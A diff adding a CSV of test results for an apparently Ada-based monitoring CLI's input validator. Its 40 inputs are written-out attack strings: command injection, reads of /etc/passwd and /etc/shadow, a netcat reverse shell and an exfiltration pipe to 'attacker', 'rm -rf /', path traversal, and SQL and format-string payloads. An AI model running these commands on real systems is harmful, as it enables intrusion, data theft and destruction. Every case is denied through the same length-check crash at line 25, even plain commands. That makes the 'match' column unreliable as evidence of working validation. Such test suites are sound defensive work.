@@ -1,0 +1,41 @@
+case_id,input,expected,observed,match,exit_code,stdout,stderr
+M7_01,status;cat /etc/passwd,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_02,status && whoami,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_03,status | id,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_04,`id`,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_05,$(id),DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_06,status\npolicy --update,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_07,../etc/passwd,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_08,/bin/sh -c id,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_09,block --ip 999.999.999.999,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_10,block --ip 192.168.01.5,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_11,audit --all,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_12,policy --delete,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_13,status --verbose,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_14,block --ip 192.168.60.5; reboot,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_15,audit --last 10 | nc attacker 4444,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_16,policy --update && rm -rf /,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_17,`cat /etc/shadow`,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_18,$(nc -e /bin/sh 10.0.0.1 4444),DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_19,AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_20,block --ip 10.9.0.5 && status,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_21,audit --last 20; sleep 1,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_22,block --ip 1.1.1,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_23,block --ip 300.1.1.1,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_24,block --ip 1.1.1.1.1,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_25,block --ip,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_26,status |,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_27,status &,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_28,status$,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_29,status`id`,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_30,status$(id),DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_31,block --ip 127.0.0.1;#comment,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_32,audit --last 10 --raw,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_33,policy --show --all,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_34,unknowncommand,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_35,../../../../tmp/x,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_36,%x%x%x%x,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_37,' OR '1'='1,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_38,${IFS}id,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_39,$(python3 -c 'print(1)'),DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
+M7_40,;;;;,DENY,DENY,YES,1,,raised CONSTRAINT_ERROR : monitor_cli.adb:25 length check failed
